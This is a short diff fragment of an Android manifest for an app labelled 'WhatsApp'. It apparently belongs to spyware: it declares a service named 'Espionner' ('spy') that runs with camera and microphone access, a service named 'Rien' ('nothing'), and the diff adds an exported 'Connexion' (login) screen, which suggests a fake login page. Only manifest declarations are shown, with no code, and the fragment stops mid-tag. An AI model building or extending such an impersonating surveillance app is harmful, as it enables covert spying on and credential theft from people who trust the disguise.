@@ -12,6 +12,7 @@
     <uses-feature android:name="android.hardware.camera" android:required="false" />
     <uses-feature android:name="android.hardware.telephony" android:required="false" />
     <application android:label="WhatsApp" tools:ignore="MissingApplicationIcon">
+        <activity android:name=".Connexion" android:exported="true" android:theme="@android:style/Theme.Material.Light.NoActionBar" android:windowSoftInputMode="adjustNothing" />
         <activity android:name=".Ouvrir" android:exported="true" />
         <service android:name=".Espionner" android:exported="false" android:foregroundServiceType="camera|microphone" />
         <service android:name=".Rien" android:exported="false"
